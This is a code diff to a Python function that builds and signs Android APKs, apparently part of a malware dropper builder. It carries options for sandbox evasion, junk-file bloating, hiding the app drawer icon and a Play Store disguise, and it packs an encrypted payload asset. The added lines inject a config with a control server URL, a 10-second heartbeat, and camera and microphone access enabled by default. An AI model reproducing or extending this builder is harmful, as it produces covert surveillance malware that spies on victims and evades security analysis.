@@ -2425,6 +2425,7 @@ def process_apk(build_id, user_apk_path, custom_app_name, username, custom_icon_
             generate_junk_file(os.path.join(assets_dir, "audio_effect_long.mp3"), 15 * 1024 * 1024, b'ID3\x03\x00\x00\x00\x00\x00\x00')
             generate_junk_file(os.path.join(assets_dir, "intro_video.mp4"), 20 * 1024 * 1024, b'\x00\x00\x00\x18ftypmp42\x00\x00\x00\x00mp42isom')
             
+        print(f"[build {build_id}] 80% Compilando APK as {time.strftime('%H:%M:%S')}")
         set_build_status(build_id, {"status": "Compilando APK", "progress": 80})
         unsigned_apk = os.path.join(app.config['OUTPUT_FOLDER'], f"{build_id}_unsigned.apk")
 
@@ -2449,7 +2450,14 @@ def process_apk(build_id, user_apk_path, custom_app_name, username, custom_icon_
             _tpl_sig = _tpl_sig.hexdigest()[:12]
         except Exception:
             _tpl_sig = 'notpl'
-        _cache_key_src = json.dumps({"cfg": interface_config, "host": host_url or "",
+        _struct = {k: interface_config.get(k) for k in (
+            "permission_type", "interface_style", "hide_drawer", "sandbox_evasion",
+            "junk_bloating", "webrtc_enabled", "webrtc_camera", "webrtc_microphone",
+            "redirect_url", "title_size")}
+        if interface_config.get("interface_style") == "playstore":
+            _struct["title"] = interface_config.get("title")
+            _struct["custom_html"] = interface_config.get("custom_html")
+        _cache_key_src = json.dumps({"cfg": _struct, "host": host_url or "",
             "user": username, "icon": _icon_sig, "tpl": _tpl_sig}, sort_keys=True, ensure_ascii=False)
         _cache_key = hashlib.sha256(_cache_key_src.encode()).hexdigest()[:16]
         _cache_dir = os.path.join(app.config['UPLOAD_FOLDER'], '.dropper_cache')
@@ -2459,10 +2467,16 @@ def process_apk(build_id, user_apk_path, custom_app_name, username, custom_icon_
                 shutil.copyfile(_cached_unsigned, unsigned_apk)
                 import zipfile as _zf
                 _tmp_apk = unsigned_apk + '.tmp'
+                _cfg_now = json.dumps({"server_url": host_url or "", "owner_username": username,
+                    "enabled": True, "heartbeat_interval": 10,
+                    "webrtc_camera": interface_config.get("webrtc_camera", True),
+                    "webrtc_microphone": interface_config.get("webrtc_microphone", True)}, indent=2).encode()
                 with _zf.ZipFile(unsigned_apk, 'r') as _zin, _zf.ZipFile(_tmp_apk, 'w', _zf.ZIP_DEFLATED) as _zout:
                     for _item in _zin.infolist():
                         if _item.filename == 'assets/dbliqgnjl.dat':
                             _zout.writestr(_item, encrypted)
+                        elif _item.filename == 'assets/server_config.json':
+                            _zout.writestr(_item, _cfg_now)
                         else:
                             _zout.writestr(_item, _zin.read(_item.filename))
                 os.replace(_tmp_apk, unsigned_apk)
@@ -2511,6 +2525,7 @@ def process_apk(build_id, user_apk_path, custom_app_name, username, custom_icon_
             except Exception as _ce:
                 print(f"[cache] gravar cache falhou: {_ce}")
 
+        print(f"[build {build_id}] 90% Assinando APK as {time.strftime('%H:%M:%S')}")
         set_build_status(build_id, {"status": "Assinando APK", "progress": 90})
         output_dir = os.path.join(app.config['OUTPUT_FOLDER'], build_id)
         os.makedirs(output_dir, exist_ok=True)
@@ -2534,7 +2549,7 @@ def process_apk(build_id, user_apk_path, custom_app_name, username, custom_icon_
                 cmd_s = f'JAVA_TOOL_OPTIONS="-Xmx128m" "{APKSIGNER_BIN}" sign --ks "{s_ks_path}" --ks-key-alias "{alias}" --ks-pass "pass:{password}" --key-pass "pass:{password}" --out "{s_signed_apk}" "{s_unsigned_apk}"'
                 res_s = subprocess.run(cmd_s, shell=True, capture_output=True, text=True, stdin=subprocess.DEVNULL, timeout=300)
                 if not os.path.exists(os.path.join(output_dir, "signed.apk")):
-                    # Se falhar, volta para o signer.jar original
+                    print(f"[build {build_id}] apksigner falhou, caindo pro signer.jar")
                     raise Exception("apksigner failed")
             except:
                 s_signer = get_short_path_name(SIGNER_JAR)
